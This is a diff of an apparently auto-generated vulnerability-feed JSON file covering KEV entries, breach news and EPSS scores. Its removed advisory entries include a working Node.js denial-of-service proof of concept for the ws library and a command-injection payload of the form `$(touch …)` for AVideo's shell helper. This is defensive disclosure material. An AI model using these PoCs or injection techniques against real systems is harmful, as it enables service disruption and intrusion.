@@ -1,14 +1,14 @@
 {
-  "generated": "2026-12-31T14:29:26.935595+00:00",
-  "total": 21,
-  "exploited_now": 10,
+  "generated": "2026-12-31T21:24:25.837668+00:00",
+  "total": 17,
+  "exploited_now": 9,
   "kev": 9,
   "kev_catalog_read": true,
   "ssvc_unchecked": 1,
-  "zero_day": 2,
-  "high_epss": 1,
+  "zero_day": 3,
+  "high_epss": 0,
   "my_stack": 3,
-  "run_id": "52981660967",
+  "run_id": "53040426047",
   "changes": [],
   "breaches": [
     {
@@ -20,7 +20,14 @@
       "published": "2026-12-30T14:30:42+00:00",
       "source": "Have I Been Pwned",
       "accounts": 8945406,
-      "also": []
+      "also": [
+        {
+          "title": "Vail Resorts data breach exposed personal info of 8.9 million guests",
+          "link": "https://www.bleepingcomputer.com/news/security/vail-resorts-data-breach-exposed-personal-info-of-89-million-guests/",
+          "source": "Bleeping Computer",
+          "published": "2026-12-31T15:49:47+00:00"
+        }
+      ]
     },
     {
       "kind": "wa",
@@ -72,20 +79,54 @@
     },
     {
       "kind": "news",
-      "title": "Spanish soccer federation hit by cyberattack ahead of winter transfer window",
+      "title": "Anthropic confirms failed cyberattacks amid Google AI breach",
       "detail": "",
-      "link": "https://therecord.media/spain-football-rfef-cyberattack",
-      "published": "2026-12-31T13:15:00+00:00",
+      "link": "https://www.bleepingcomputer.com/news/security/anthropic-confirms-failed-cyberattacks-amid-google-ai-breach/",
+      "published": "2026-12-31T16:14:11+00:00",
+      "source": "Bleeping Computer",
+      "also": []
+    },
+    {
+      "kind": "news",
+      "title": "ZeroTier Discloses Breach Linked to Suspected Zero-Day, Urges Users to Recreate Networks",
+      "detail": "",
+      "link": "https://thehackernews.com/2026/12/zerotier-discloses-breach-linked-to.html",
+      "published": "2026-12-31T15:17:26+00:00",
+      "source": "The Hacker News Security",
+      "also": []
+    },
+    {
+      "kind": "news",
+      "title": "Zoho confirms data breach after hackers compromise employee accounts",
+      "detail": "",
+      "link": "https://www.bleepingcomputer.com/news/security/zoho-confirms-data-breach-after-hackers-compromise-employee-accounts/",
+      "published": "2026-12-31T14:45:30+00:00",
+      "source": "Bleeping Computer",
+      "also": [
+        {
+          "title": "Zoho Confirms Hackers Stole Customer Data After Compromising Two Employee Accounts",
+          "link": "https://thehackernews.com/2026/12/zoho-confirms-hackers-stole-customer.html",
+          "source": "The Hacker News Security",
+          "published": "2026-12-31T01:18:44+00:00"
+        }
+      ]
+    },
+    {
+      "kind": "news",
+      "title": "Italian luxury brand Brunello Cucinelli confirms data theft, ransom demand",
+      "detail": "",
+      "link": "https://therecord.media/brunello-cucinelli-confirms-data-breach-ransom",
+      "published": "2026-12-31T14:37:00+00:00",
       "source": "The Record by Recorded Future",
       "also": []
     },
     {
       "kind": "news",
-      "title": "Zoho Confirms Hackers Stole Customer Data After Compromising Two Employee Accounts",
+      "title": "Spanish soccer federation hit by cyberattack ahead of winter transfer window",
       "detail": "",
-      "link": "https://thehackernews.com/2026/12/zoho-confirms-hackers-stole-customer.html",
-      "published": "2026-12-31T01:18:44+00:00",
-      "source": "The Hacker News Security",
+      "link": "https://therecord.media/spain-football-rfef-cyberattack",
+      "published": "2026-12-31T13:15:00+00:00",
+      "source": "The Record by Recorded Future",
       "also": []
     }
   ],
@@ -108,66 +149,54 @@
           "url": "https://www.crowdstrike.com/en-us/cybersecurity-101/artificial-intelligence/artex/"
         }
       ],
-      "headlines": [
-        {
-          "title": "Clear Rules, Creative Excuses: What Using ARTEX Teaches Us About Guardrails",
-          "link": "https://unit42.paloaltonetworks.com/what-using-artex-teaches-us-about-guardrails/",
-          "published": "2026-12-30T21:00:43+00:00",
-          "source": "Unit 42 (Palo Alto)"
-        }
-      ]
+      "headlines": []
     }
   ],
   "findings": [
     {
-      "id": "https://thehackernews.com/2026/12/hacker-exploits-critical-citrix.html",
-      "title": "Hacker Exploits Critical Citrix NetScaler Flaw to Obtain 94 Unauthorized Sessions in 8 Seconds",
-      "summary": "A mass exploitation campaign has targeted thousands of Citrix NetScaler endpoints using a now-patched authentication bypass vulnerability, according to new findings from SOCRadar.\n\nThe activity, which took place on December 24, 2026, scanned 9,337 Citrix NetScaler endpoints located in 69 countries for CVE-2026-19490 (CVSS score: 9.3), an authentication bypass vulnerability that was patched by",
-      "link": "https://thehackernews.com/2026/12/hacker-exploits-critical-citrix.html",
-      "published": "2026-12-30T15:18:58+00:00",
-      "source": "The Hacker News Security",
+      "id": "CVE-2026-160777",
+      "title": "CVE-2026-160777 \u2014 Halo Service Solutions HaloPSA Authentication Bypass Using an Alternate Path or Channel Vulnerability",
+      "summary": "Vendor: Halo Service Solutions | Product: HaloPSA. Halo Service Solutions HaloPSA contains an authentication bypass using an alternate path or channel vulnerability in the /api/Tickets endpoint that allows an unauthenticated attacker to access trusted ticket-import functionality and execute attacker-controlled SQL operations as the HaloPSA database login. This can be used to create an Administrator API application, reset administrator passwords, and delete tickets. Required action: Apply mitigations in accordance with vendor instructions, ensuring compliance with CISA\u2019s BOD 26-04 Prioritizing Security Updates Based on Risk (see URL in Notes) guidance and CISA\u2019s \u201cForensics Triage Requirements\u201d (see URL in Notes). Follow applicable BOD 26-04 guidance for cloud services or discontinue use of the product if mitigations are unavailable. Stakeholders are responsible for evaluating each asset's internet exposure and ensuring adherence to BOD 26-04 patching guidelines. (due 2027-01-03)",
+      "link": "https://nvd.nist.gov/vuln/detail/CVE-2026-160777",
+      "published": "2026-12-31",
+      "source": "CISA KEV",
       "tags": [
-        "news",
-        "zeroday"
+        "cisa",
+        "kev",
+        "actively-exploited"
       ],
       "cve_ids": [
-        "CVE-2026-19490"
+        "CVE-2026-160777"
       ],
+      "is_kev": true,
       "in_kev": true,
-      "kev_date_added": "2026-09-09",
-      "kev_due_date": "2026-09-12",
-      "kev_vendor": "Citrix",
-      "kev_product": "NetScaler",
+      "kev_date_added": "2026-12-31",
+      "kev_due_date": "2027-01-03",
+      "kev_vendor": "Halo Service Solutions",
+      "kev_product": "HaloPSA",
       "kev_ransomware": false,
       "kev_forensic_triage": true,
       "is_zero_day": true,
       "is_high_severity": true,
-      "is_priority_product": true,
+      "is_priority_product": false,
       "sources": [
         {
-          "source": "The Hacker News Security",
-          "link": "https://thehackernews.com/2026/12/hacker-exploits-critical-citrix.html",
+          "source": "CISA KEV",
+          "link": "https://nvd.nist.gov/vuln/detail/CVE-2026-160777",
           "cve_ids": [
-            "CVE-2026-19490"
+            "CVE-2026-160777"
           ]
         }
       ],
-      "epss": 0.74238,
-      "epss_percentile": 0.99508,
+      "epss": 0.01446,
+      "epss_percentile": 0.74947,
       "packages": [
         {
           "ecosystem": "",
-          "name": "NetScaler ADC",
-          "affected": ">= 14.1, <= 73.32; >= 13.1, <= 63.21",
-          "fixed": "",
-          "cve": "CVE-2026-19490"
-        },
-        {
-          "ecosystem": "",
-          "name": "NetScaler Gateway",
-          "affected": ">= 14.1, <= 73.32; >= 13.1, <= 63.21",
-          "fixed": "",
-          "cve": "CVE-2026-19490"
+          "name": "Halo Service Solutions HaloPSA",
+          "affected": "< 2.250.115; >= 2.251.0, < 2.264.9",
+          "fixed": "2.250.115; 2.264.9",
+          "cve": "CVE-2026-160777"
         }
       ],
       "ssvc": {
@@ -219,8 +248,8 @@
           ]
         }
       ],
-      "epss": 0.00798,
-      "epss_percentile": 0.58412,
+      "epss": 0.01399,
+      "epss_percentile": 0.74177,
       "packages": [
         {
           "ecosystem": "",
@@ -280,8 +309,8 @@
           ]
         }
       ],
-      "epss": 0.01263,
-      "epss_percentile": 0.71444,
+      "epss": 0.02206,
+      "epss_percentile": 0.83692,
       "packages": [
         {
           "ecosystem": "",
@@ -376,8 +405,8 @@
         }
       ],
       "exploited_now": true,
-      "epss": 0.00808,
-      "epss_percentile": 0.58717,
+      "epss": 0.01346,
+      "epss_percentile": 0.73158,
       "packages": [
         {
           "ecosystem": "",
@@ -435,8 +464,8 @@
           ]
         }
       ],
-      "epss": 0.00679,
-      "epss_percentile": 0.54019,
+      "epss": 0.0167,
+      "epss_percentile": 0.78287,
       "packages": [
         {
           "ecosystem": "",
@@ -489,8 +518,8 @@
           ]
         }
       ],
-      "epss": 0.0076,
-      "epss_percentile": 0.5711,
+      "epss": 0.01693,
+      "epss_percentile": 0.78588,
       "packages": [
         {
           "ecosystem": "",
@@ -543,8 +572,8 @@
           ]
         }
       ],
-      "epss": 0.0054,
-      "epss_percentile": 0.46749,
+      "epss": 0.00983,
+      "epss_percentile": 0.6426,
       "packages": [
         {
           "ecosystem": "",
@@ -597,8 +626,8 @@
           ]
         }
       ],
-      "epss": 0.00613,
-      "epss_percentile": 0.5077,
+      "epss": 0.01024,
+      "epss_percentile": 0.65452,
       "packages": [
         {
           "ecosystem": "",
@@ -651,8 +680,8 @@
           ]
         }
       ],
-      "epss": 0.01479,
-      "epss_percentile": 0.75516,
+      "epss": 0.03891,
+      "epss_percentile": 0.90877,
       "packages": [
         {
           "ecosystem": "",
@@ -671,15 +700,15 @@
       "stack_match": []
     },
     {
-      "id": "https://www.securityweek.com/cisa-urges-immediate-patching-of-seven-exploited-vulnerabilities/",
-      "title": "CISA Urges Immediate Patching of Seven Exploited Vulnerabilities",
-      "summary": "The cybersecurity agency added GLPI, Carel boss, Nu.Validator, Movable Type, SonicWall SMA 1000, and Rocket flaws to the KEV catalog. The post CISA Urges Immediate Patching of Seven Exploited Vulnerabilities appeared first on SecurityWeek .",
-      "link": "https://www.securityweek.com/cisa-urges-immediate-patching-of-seven-exploited-vulnerabilities/",
-      "published": "2026-12-30T17:34:33+00:00",
-      "source": "SecurityWeek",
+      "id": "https://thehackernews.com/2026/12/zerotier-discloses-breach-linked-to.html",
+      "title": "ZeroTier Discloses Breach Linked to Suspected Zero-Day, Urges Users to Recreate Networks",
+      "summary": "ZeroTier has disclosed details of a breach that involved unauthorized access to its systems by leveraging a suspected zero-day vulnerability in its Legacy Central platform.\n\nAccording to the virtual networking solutions provider, the incident occurred between December 18 and 22, 2026, and targeted its internal network, databases and limited billing data, and potentially code repositories.\n\nIn",
+      "link": "https://thehackernews.com/2026/12/zerotier-discloses-breach-linked-to.html",
+      "published": "2026-12-31T15:17:26+00:00",
+      "source": "The Hacker News Security",
       "tags": [
         "news",
-        "research"
+        "zeroday"
       ],
       "cve_ids": [],
       "in_kev": false,
@@ -689,19 +718,19 @@
       "kev_product": null,
       "kev_ransomware": false,
       "kev_forensic_triage": false,
-      "is_zero_day": false,
+      "is_zero_day": true,
       "is_high_severity": true,
-      "is_priority_product": true,
+      "is_priority_product": false,
       "sources": [
         {
-          "source": "SecurityWeek",
-          "link": "https://www.securityweek.com/cisa-urges-immediate-patching-of-seven-exploited-vulnerabilities/",
+          "source": "The Hacker News Security",
+          "link": "https://thehackernews.com/2026/12/zerotier-discloses-breach-linked-to.html",
           "cve_ids": []
         }
       ],
-      "exploited_now": true,
       "epss": null,
       "epss_percentile": null,
+      "exploited_now": false,
       "stack_match": []
     },
     {
@@ -743,7 +772,7 @@
     {
       "id": "https://www.tenable.com/blog/glibhit-confusedtcp-bunkerbuster-and-rootrelic-frequently-asked-questions-about-four-linux",
       "title": "glib*hit, ConfusedTCP, BunkerBuster and RootRelic: Frequently asked questions about four Linux vulnerabilities",
-      "summary": "Four separate Linux flaws were disclosed in December 2026, and two can be reached over the network. Exploit code is public for glib*hit, which can let a local user gain root. A public repository claims to trigger ConfusedTCP, but we have not verified it. We were not aware of any of the four being exploited in the wild when this blog was published. Change log Update December 30: The blog has been updated to include additional mitigation guidance for ConfusedTCP, BunkerBuster and RootRelic, along with the status of Ubuntu's cloud kernels for BunkerBuster. Click here to review the change log history Update December 30: The blog has been updated to include additional mitigation guidance for ConfusedTCP, BunkerBuster and RootRelic, along with the status of Ubuntu's cloud kernels for BunkerBuster. December 30: Original publication. Key takeaways glib*hit is a glibc flaw that can let a local user gain root. One of the researchers who found it published exploit code on December 30. Several major distributions, including Debian 12 and 13, have released updates. ConfusedTCP is a Linux kernel flaw that can let a remote, unauthenticated attacker corrupt kernel memory and crash a server. Six upstream kernel branches, from 6.1 to 7.4, now have fixes, as do Debian 12 and 13, but Red Hat Enterprise Linux (RHEL) had no kernel updates for it when we checked. Ikotas Labs says BunkerBuster, another kernel flaw, can let an attacker bypass a host firewall over IPv6. RootRelic in rsyslog can let a local user gain root on some default installations. Both have upstream fixes. When we checked, Debian 12 and 13 had updates for BunkerBuster but not RootRelic, and RHEL had updates for neither. Background Tenable's Research Special Operations (RSO) team compiled this FAQ about four Linux flaws disclosed in December 2026. The glib*hit fix came out on December 8, and the rsyslog maintainers published their RootRelic advisory on December 15. Researcher write-ups on ConfusedTCP, BunkerBuster and Roo",
+      "summary": "Four separate Linux flaws were disclosed in December 2026, and two can be reached over the network. Exploit code is public for glib*hit, which can let a local user gain root. A public repository claims to trigger ConfusedTCP, but we have not verified it. We were not aware of any of the four being exploited in the wild when this blog was published. Change log Update December 31: The blog has been updated to include the latest Ubuntu patch status for ConfusedTCP and BunkerBuster. It also clarifies that no exploitation in the wild has been confirmed for any of the four flaws. Click here to review the change log history Update December 31: The blog has been updated to include the latest Ubuntu patch status for ConfusedTCP and BunkerBuster. It also clarifies that no exploitation in the wild has been confirmed for any of the four flaws. Update December 30: The blog has been updated to include additional mitigation guidance for ConfusedTCP, BunkerBuster and RootRelic, along with the status of Ubuntu's cloud kernels for BunkerBuster. December 30: Original publication. Key takeaways glib*hit is a glibc flaw that can let a local user gain root. One of the researchers who found it published exploit code on December 30. Several major distributions, including Debian 12 and 13, have released updates. ConfusedTCP is a Linux kernel flaw that can let a remote, unauthenticated attacker corrupt kernel memory and crash a server. Six upstream kernel branches, from 6.1 to 7.4, now have fixes, as do Debian 12 and 13, but Red Hat Enterprise Linux (RHEL) had no kernel updates for it when we checked. Ikotas Labs says BunkerBuster, another kernel flaw, can let an attacker bypass a host firewall over IPv6. RootRelic in rsyslog can let a local user gain root on some default installations. Both have upstream fixes. When we checked, Debian 12 and 13 had updates for BunkerBuster but not RootRelic, and RHEL had updates for neither. Background Tenable's Research Special Operations (RSO) team compile",
       "link": "https://www.tenable.com/blog/glibhit-confusedtcp-bunkerbuster-and-rootrelic-frequently-asked-questions-about-four-linux",
       "published": "2026-12-31T03:20:34+00:00",
       "source": "Tenable Security Research",
@@ -782,8 +811,8 @@
           ]
         }
       ],
-      "epss": 0.01625,
-      "epss_percentile": 0.77682,
+      "epss": 0.02153,
+      "epss_percentile": 0.83292,
       "ssvc_unchecked": true,
       "packages": [
         {
@@ -870,7 +899,7 @@
         }
       ],
       "epss": 0.00371,
-      "epss_percentile": 0.32542,
+      "epss_percentile": 0.32507,
       "ssvc": {
         "exploitation": "none",
         "automatable": "no",
@@ -933,7 +962,7 @@
         }
       ],
       "epss": 0.01011,
-      "epss_percentile": 0.65085,
+      "epss_percentile": 0.651,
       "ssvc": {
         "exploitation": "poc",
         "automatable": "no",
@@ -1007,7 +1036,7 @@
         }
       ],
       "epss": 0.00552,
-      "epss_percentile": 0.47426,
+      "epss_percentile": 0.47411,
       "ssvc": {
         "exploitation": "none",
         "automatable": "yes",
@@ -1060,7 +1089,7 @@
         }
       ],
       "epss": 0.00342,
-      "epss_percentile": 0.29038,
+      "epss_percentile": 0.29008,
       "ssvc": {
         "exploitation": "poc",
         "automatable": "yes",
@@ -1112,328 +1141,12 @@
           ]
         }
       ],
-      "epss": 0.00436,
-      "epss_percentile": 0.3923,
+      "epss": 0.00462,
+      "epss_percentile": 0.41317,
       "ssvc": {
         "exploitation": "poc",
         "automatable": "no",
         "technical_impact": "partial"
-      },
-      "exploited_now": false,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-162252",
-      "title": "ws: DoS via uncaught TypeError when parsing WebSocket frames",
-      "summary": "### Impact\n\nA peer can crash the other peer's process by sending properly timed frames that trigger a bug resulting in an uncaught `TypeError`.\n\n### Proof of concept\n\n```js\nimport http from 'node:http';\nimport zlib from 'node:zlib';\nimport { Sender, WebSocketServer } from 'ws';\n\nconst wss = new WebSocketServer({\n  perMessageDeflate: true,\n  port: 0\n});\n\nwss.on('connection', function (ws) {\n  ws.on('error', console.error);\n});\n\nwss.on('listening', function () {\n  const request = http.request({\n    port: wss.address().port,\n    headers: {\n      Connection: 'Upgrade',\n      Upgrade: 'websocket',\n      'Sec-WebSocket-Extensions': 'permessage-deflate',\n      'Sec-WebSocket-Key': 'dGhlIHNhbXBsZSBub25jZQ==',\n      'Sec-WebSocket-Version': 13\n    }\n  });\n\n  request.on('error', console.error);\n\n  request.on('upgrade', function (response, socket) {\n    const data = Buffer.alloc(15 * 1024 * 1024, 'a');\n    let payload = zlib.deflateRawSync(data, {\n      finishFlush: zlib.constants.Z_SYNC_FLUSH\n    });\n\n    payload = payload.subarray(0, -4);\n\n    const options = {\n      fin: true,\n      rsv1: false,\n      opcode: 0x01,\n      mask: true,\n      readOnly: true\n    };\n\n    // A text frame with a compressed payload.\n    const frame1 = Buffer.concat(\n      Sender.frame(payload, { ...options, rsv1: true })\n    );\n\n    // A text frame with invalid UTF-8.\n    const frame2 = Buffer.concat(Sender.frame(Buffer.from([0xf8]), options));\n\n    socket.write(frame1);\n\n    setTimeout(function () {\n      socket.write(frame2);\n    }, 15);\n\n    setTimeout(function () {\n      socket.write('a');\n    }, 30);\n  });\n\n  request.end();\n});\n```\n\n### Workarounds\n\nIn vulnerable versions outside the 8.17.0 to 8.23.2 range, the issue can be prevented by disabling the `permessage-deflate` extension, which is already disabled by default on the server.\n\n### Patches\n\nThe vulnerability was fixed in ws@8.23.2 (https://github.com/websockets/ws/commit/3f52e49b796ea15af56bccfd0016e4c694477c19) and backported to ws@7.5.1",
-      "link": "https://github.com/advisories/GHSA-w7p6-25gg-jppr",
-      "published": "2026-12-30T21:17:40Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-162252"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "ws",
-          "affected": ">= 5.0.0, < 5.2.9",
-          "fixed": "5.2.9",
-          "cve": "CVE-2026-162252"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "ws",
-          "affected": ">= 6.0.0, < 6.2.8",
-          "fixed": "6.2.8",
-          "cve": "CVE-2026-162252"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "ws",
-          "affected": ">= 7.0.0, < 7.5.15",
-          "fixed": "7.5.15",
-          "cve": "CVE-2026-162252"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "ws",
-          "affected": ">= 8.0.0, < 8.23.2",
-          "fixed": "8.23.2",
-          "cve": "CVE-2026-162252"
-        }
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "kev_forensic_triage": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "sources": [
-        {
-          "source": "GitHub Security Advisories",
-          "link": "https://github.com/advisories/GHSA-w7p6-25gg-jppr",
-          "cve_ids": [
-            "CVE-2026-162252"
-          ]
-        }
-      ],
-      "epss": 0.00683,
-      "epss_percentile": 0.54195,
-      "ssvc": {
-        "exploitation": "poc",
-        "automatable": "yes",
-        "technical_impact": "partial"
-      },
-      "exploited_now": false,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-162277",
-      "title": "Glob: Incomplete fix for CVE-2026-144291 still drops absolute ignore in bundled build when root has braces and windowsPathsNoEscape is set",
-      "summary": "## Summary\n\nThe fix for GHSA-c6wh-w8c3-cv3g (CVE-2026-144291) is incomplete when `windowsPathsNoEscape` (or `allowWindowsEscape: false`) is set. An absolute `ignore` pattern is still silently dropped when the `root`/`cwd` path contains braces, so the excluded file is returned.\n\n`src/ignore.ts` now escapes the root with `escape(root, { magicalBraces: true, windowsPathsNoEscape })`. In `windowsPathsNoEscape` mode, `escape()` writes a literal brace as a class, `[{]` / `[}]`. brace-expansion doesn't know about `[...]` classes, though, so `a[{]7,8[}]` is still split at the comma when the ignore pattern is re-parsed.\n\nminimatch fixed this in 11.0.8 (784603e, \"properly escape escaped braces, leading ! and #\"): `braceExpand()` now rewrites `[{]` / `[}]` so that brace-expansion leaves them alone. But glob's lockfile pins **minimatch 11.0.5**, and `scripts/build.sh` bundles that version into `index.min.js`. The bundle is what `import 'glob'` and `require('glob')` load (the `\".\"` export). The bundled `braceExpand` has no class handling:\n\n```\nnobrace||!/\\{(?:(?!\\{).)*\\}/.test(o)?[o]:ae(o,{max:t.braceExpandMax})\n```\n\nSo the default entry point of every fixed release still behaves like the vulnerable one in this mode. `glob/raw` (unbundled) is fine only when the installed minimatch happens to be at least 11.0.8. `\"minimatch\": \"^11.0.5\"` also allows 11.0.5 to 11.0.7.\n\n## Reproduction\n\n```js\n// node repro.mjs <scratch-dir>\nimport * as bundled from 'glob'          // \".\" export -> index.min.js\nimport * as raw from 'glob/raw'\nimport { mkdirSync, writeFileSync } from 'node:fs'\nimport { join } from 'node:path'\n\nconst root = join(process.argv[2], 'a{7,8}')\nmkdirSync(root, { recursive: true })\nwriteFileSync(join(root, 'skip.log'), 'secret')\nwriteFileSync(join(root, 'keep.txt'), 'ok')\n\nfor (const w of [false, true]) {\n  const o = { root, cwd: root, ignore: ['/skip.log'], windowsPathsNoEscape: w }\n  console.log('windowsPathsNoEscape=' + w,\n    'bundled:', bundled.globSync('/*', o).map(p =>",
-      "link": "https://github.com/advisories/GHSA-hp5p-9wvv-f553",
-      "published": "2026-12-30T21:04:49Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-162277"
-      ],
-      "packages": [
-        {
-          "ecosystem": "npm",
-          "name": "glob",
-          "affected": ">= 14.0.6, < 14.0.8",
-          "fixed": "14.0.8",
-          "cve": "CVE-2026-162277"
-        },
-        {
-          "ecosystem": "npm",
-          "name": "glob",
-          "affected": ">= 15.0.0, < 15.0.1",
-          "fixed": "15.0.1",
-          "cve": "CVE-2026-162277"
-        }
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "kev_forensic_triage": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "sources": [
-        {
-          "source": "GitHub Security Advisories",
-          "link": "https://github.com/advisories/GHSA-hp5p-9wvv-f553",
-          "cve_ids": [
-            "CVE-2026-162277"
-          ]
-        }
-      ],
-      "epss": 0.00483,
-      "epss_percentile": 0.4296,
-      "ssvc": {
-        "exploitation": "none",
-        "automatable": "no",
-        "technical_impact": "partial"
-      },
-      "exploited_now": false,
-      "stack_match": []
-    },
-    {
-      "id": "CVE-2026-64625",
-      "title": "AVideo has an incomplete fix for CVE-2026-45578: `execAsync()` re-wrapping in `sh -c \"\u2026\"`",
-      "summary": "# Responsible-disclosure draft \u2014 AVideo\n\n**Title:** Incomplete fix for CVE-2026-45578: `execAsync()` re-wrapping in `sh -c \"\u2026\"` re-enables OS command injection via `$()`/backtick despite `escapeshellarg()`\n\n**Summary**\n\nThe remediation for CVE-2026-45578 (GHSA-xw67-cg5f-4m2r) replaced unsafe single-quote interpolation in `plugin/Live/on_publish.php` with `escapeshellarg()` per token \u2014 the primitive the advisory recommended and that the project already uses in ~137 places. However, the patched code forwards the assembled command to the shared helper `execAsync()` (`objects/functionsExec.php`), which re-embeds the whole string inside an **outer double-quoted** `sh -c`:\n\n```php\n$command = addcslashes($command, '\"');   // escapes only \"\n$cmd = \"nohup sh -c \\\"$command & echo \\\\$!\\\" > /dev/null 2>&1 &\";\nexec($cmd);\n```\n\nInside those double quotes, `$( \u2026 )` command substitution and backticks remain active even when the value is wrapped in `escapeshellarg()`'s single quotes, and `addcslashes($command,'\"')` does not neutralise `$` or `` ` ``. A value carrying a `$( \u2026 )` payload therefore executes arbitrary commands \u2014 same sink, same impact as the original CVE.\n\nThis affects every `execAsync()` caller that forwards attacker-influenced data protected only by `escapeshellarg()`. The standalone FFmpeg path (`sanitizeFFmpegCommand()`) is the lone predecessor that strips `$()`/`` ` ``, and is not affected.\n\n**Proof (benign)**\n\nRunning the unmodified upstream `execAsync()` with a command built exactly as patched `on_publish.php` does, where one `escapeshellarg()`-quoted token is `$(touch /tmp/SENTINEL)`, creates the sentinel file \u2014 confirming command substitution. A control using `sanitizeFFmpegCommand()` (which strips `$()`) does not, and a benign value does not. No destructive action is performed; the sentinel is an empty marker file.\n\n**Remediation**\n\nFix the helper, not each call site:\n- have `execAsync()` execute via an **argv array** without a shell\n  (`proc_open` array form ",
-      "link": "https://github.com/advisories/GHSA-rc5x-vh5v-473f",
-      "published": "2026-12-30T19:18:29Z",
-      "source": "GitHub Security Advisories",
-      "tags": [
-        "github",
-        "advisories",
-        "oss"
-      ],
-      "cve_ids": [
-        "CVE-2026-64625"
-      ],
-      "packages": [
-        {
-          "ecosystem": "composer",
-          "name": "wwbn/avideo",
-          "affected": "<= 29.0",
-          "fixed": "29.1.0",
-          "cve": "CVE-2026-64625"
-        }
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "kev_forensic_triage": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "sources": [
-        {
-          "source": "GitHub Security Advisories",
-          "link": "https://github.com/advisories/GHSA-rc5x-vh5v-473f",
-          "cve_ids": [
-            "CVE-2026-64625"
-          ]
-        }
-      ],
-      "epss": 0.00351,
-      "epss_percentile": 0.30135,
-      "ssvc": {
-        "exploitation": "none",
-        "automatable": "yes",
-        "technical_impact": "total"
-      },
-      "exploited_now": false,
-      "stack_match": []
-    },
-    {
-      "id": "https://thehackernews.com/2026/12/ubiquiti-patches-critical.html",
-      "title": "Ubiquiti Patches Critical Authentication Bypass Flaw in UniFi Routers, Gateways, and Firewalls",
-      "summary": "UniFi has released security updates to address 10 security flaws in UniFi OS, including critical bugs that could be exploited to expose sensitive information and bypass authentication.\n\nThe list of critical- and high-severity flaws is below -\n\n\n  CVE-2026-162355 (CVSS score: 9.6) - An external control of file name or path vulnerability that could be exploited by an attacker with access to the",
-      "link": "https://thehackernews.com/2026/12/ubiquiti-patches-critical.html",
-      "published": "2026-12-30T15:07:26+00:00",
-      "source": "The Hacker News Security",
-      "tags": [
-        "news",
-        "zeroday"
-      ],
-      "cve_ids": [
-        "CVE-2026-162355"
-      ],
-      "in_kev": false,
-      "kev_date_added": null,
-      "kev_due_date": null,
-      "kev_vendor": null,
-      "kev_product": null,
-      "kev_ransomware": false,
-      "kev_forensic_triage": false,
-      "is_zero_day": false,
-      "is_high_severity": true,
-      "is_priority_product": false,
-      "sources": [
-        {
-          "source": "The Hacker News Security",
-          "link": "https://thehackernews.com/2026/12/ubiquiti-patches-critical.html",
-          "cve_ids": [
-            "CVE-2026-162355"
-          ]
-        }
-      ],
-      "epss": 0.00524,
-      "epss_percentile": 0.45742,
-      "packages": [
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc Cloud Keys",
-          "affected": "< 6.1.13",
-          "fixed": "6.1.13",
-          "cve": "CVE-2026-162355"
-        },
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc Network Video Recorders",
-          "affected": "< 6.1.13",
-          "fixed": "6.1.13",
-          "cve": "CVE-2026-162355"
-        },
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc Enterprise Network Video Recorders",
-          "affected": "< 6.1.13",
-          "fixed": "6.1.13",
-          "cve": "CVE-2026-162355"
-        },
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc Network Attached Storage",
-          "affected": "< 6.1.13",
-          "fixed": "6.1.13",
-          "cve": "CVE-2026-162355"
-        },
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc Enterprise Network Attached Storage",
-          "affected": "< 6.1.13",
-          "fixed": "6.1.13",
-          "cve": "CVE-2026-162355"
-        },
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc Dream Machines",
-          "affected": "< 6.1.13",
-          "fixed": "6.1.13",
-          "cve": "CVE-2026-162355"
-        },
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc Dream Routers",
-          "affected": "< 6.1.13",
-          "fixed": "6.1.13",
-          "cve": "CVE-2026-162355"
-        },
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc Dream Wall",
-          "affected": "< 6.1.13",
-          "fixed": "6.1.13",
-          "cve": "CVE-2026-162355"
-        },
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc Cloud Gateways",
-          "affected": "< 6.1.13",
-          "fixed": "6.1.13",
-          "cve": "CVE-2026-162355"
-        },
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc Enterprise Firewalls",
-          "affected": "< 6.1.13",
-          "fixed": "6.1.13",
-          "cve": "CVE-2026-162355"
-        },
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc Express 7",
-          "affected": "< 5.2.18",
-          "fixed": "5.2.18",
-          "cve": "CVE-2026-162355"
-        },
-        {
-          "ecosystem": "",
-          "name": "Ubiquiti Inc UniFi OS Server",
-          "affected": "< 6.0.27",
-          "fixed": "6.0.27",
-          "cve": "CVE-2026-162355"
-        }
-      ],
-      "ssvc": {
-        "exploitation": "none",
-        "automatable": "no",
-        "technical_impact": "total"
       },
       "exploited_now": false,
       "stack_match": []
